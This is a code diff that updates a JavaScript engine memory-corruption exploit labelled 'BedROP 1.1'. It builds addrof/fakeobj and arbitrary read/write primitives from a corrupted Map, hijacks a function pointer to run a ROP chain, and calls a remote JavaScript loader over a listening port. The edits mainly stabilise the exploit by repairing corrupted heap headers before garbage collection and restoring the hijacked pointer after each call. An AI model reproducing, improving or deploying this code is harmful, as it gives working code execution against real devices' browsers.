@@ -164,9 +164,9 @@
         let VICTIM_MARKERS, OOB2_MARKERS;
         let victim_arr, sentinel_obj, obj_arr, oob2;
         let double_template, template_biguint, template_obj_arr, string2;
-
+        let map1 = null;
         for (let attempt = 0; attempt < 8 && oob_arr_temp === null; attempt++) {
-            let map1 = new Map();
+            map1 = new Map();
             map1.set(1, 1);
             map1.set(hole, 1);
 
@@ -553,21 +553,21 @@
         
         // Materialize fake objects
         const fake_rw = create_fakeobj_unstable(fake_rw_obj);
-        let fake_rw_addr = addrof_unstable(fake_rw);
+        // let fake_rw_addr = addrof_unstable(fake_rw);
         
         const fake_victim = create_fakeobj_unstable(fake_bui64_arr_obj);
-        let fake_victim_addr = addrof_unstable(fake_victim);
+        // let fake_victim_addr = addrof_unstable(fake_victim);
         
         const fake_obj_arr = create_fakeobj_unstable(fake_obj_arr_obj);
-        let fake_obj_arr_addr = addrof_unstable(fake_obj_arr);
+        // let fake_obj_arr_addr = addrof_unstable(fake_obj_arr);
         
         const fake_rop = create_fakeobj_unstable(fake_rop_arr_obj);
-        let fake_rop_addr = addrof_unstable(fake_rop);
+        // let fake_rop_addr = addrof_unstable(fake_rop);
         
-        await log("This is the addr of fake_rw materialized : " + toHex(fake_rw_addr));
-        await log("This is the addr of fake_victim materialized : " + toHex(fake_victim_addr));
-        await log("This is the addr of fake_obj_arr materialized : " + toHex(fake_obj_arr_addr));
-        await log("This is the addr of fake_rop materialized : " + toHex(fake_rop_addr));
+        // await log("This is the addr of fake_rw materialized : " + toHex(fake_rw_addr));
+        // await log("This is the addr of fake_victim materialized : " + toHex(fake_victim_addr));
+        // await log("This is the addr of fake_obj_arr materialized : " + toHex(fake_obj_arr_addr));
+        // await log("This is the addr of fake_rop materialized : " + toHex(fake_rop_addr));
         // Now we have OOB, Victim and Obj to make stable primitives
         
         function addrof_compressed(obj) {
@@ -687,17 +687,27 @@
         if (BigInt(string2_value) !== 0x54584554n) {
             throw new Error("Could not create stable primitives. Try again.");
         }
-        await log("Got stable rw primitive");
-        // Heal the corrupted array: repoint its elements at a real donor
-        // FixedDoubleArray AND shrink its length to match. The original code
-        // only swapped elements, leaving length=512 over a 2-element store;
-        // the GC then reads 512 slots past the store and traces garbage.
-        // This build has 64-bit slots: elements at +0x10, length at +0x18.
+        // ---- Heal BEFORE any await (each await is a GC window) ------------
+        // cand's JSArray header: repoint elements at a real donor store and
+        // shrink length to match (64-bit slots: elements +0x10, length +0x18).
         let donor = [0.0, 0.0];
         const donor_addr = addrof(donor);
         write64(jsarr_addr + 16n, read64(donor_addr + 16n));
         write64(jsarr_addr + 24n, read64(donor_addr + 24n));
-
+                // CRITICAL: the abandoned original store at jsarr_addr+0x20 still has
+        // its OWN length field (jsarr_addr+0x28) set to Smi 512 by the setup
+        // block. Even though cand no longer points at it, the GC sweeper reads
+        // that header, computes size 0x1010, and swallows every following
+        // object (VICTIM_MARKERS, victim_arr, obj_arr, oob2, ...) into the dead
+        // store's range, freeing them while live references remain. Restore
+        // its real length (3 doubles -> Smi 6) so the iterator advances correctly.
+        write64(jsarr_addr + 0x28n, 6n);
+        // Neutralize the corrupted map table.
+        const clean_map   = new Map();
+        const clean_table = read64(addrof(clean_map) + 0x18n);
+        write64(addrof(map1) + 0x18n, clean_table);
+        
+        await log("Got stable rw primitive");
 
         function get_backing_store(typed_array) {
             const obj_addr = addrof(typed_array);
@@ -905,7 +915,8 @@
 
         
         // Overwrite chi to point to fake_chi
-        write64(fti_addr + 0x30n, fake_chi + 1n);
+        const orig_chi_tagged = read64(fti_addr + 0x30n);
+        // write64(fti_addr + 0x30n, fake_chi + 1n);
         
         // Create fake_chi
         const chi_map      = read64(chi_addr + 0x00n);
@@ -925,6 +936,7 @@
             const x21_leak = fake_chi_full + 0x1n;
             const pivot_vtable = fake_chi_full + 0x600n;
             const restore_context = fake_chi_full + 0xB00n;
+            write64(fti_addr + 0x30n, fake_chi + 1n);
 
             function dispatch_callback(target, x0 = 0n, x2 = 0n) {
                 write64(x21_leak + 0xF20n, target);
@@ -1062,9 +1074,8 @@
             const x28_leak = read64(dump_chain_area + 0xB0n);
             const x26_restore = x26_leak & ~1n;
 
-
             // ACTUAL FUNCTION CALL with full register restore
-
+            
             pivot_to(rop_chain_addr);
 
             // gadget12 dispatches through the stack trampoline.
@@ -1177,6 +1188,8 @@
             write64(rop_chain_addr + 0x308n, rop_epilogue);               // x30
 
             func.callable.apply(func, zeroArray);
+            write64(fti_addr + 0x30n, orig_chi_tagged);
+
             return read64(fake_rop_return_full);
         }
 
@@ -1480,9 +1493,8 @@
                 await log("listener dead - rebuilding on port " + PORT);
             }
         }
-        await log("BedROP 1.0 by teseting. Thanks to Gezine");
-        remote_js_loader();
-
+        await log("BedROP 1.1 by teseting. Thanks to Gezine");
+        remote_js_loader();        
         
     } catch (e) {                
         await log('EXCEPTION: ' + e.message);
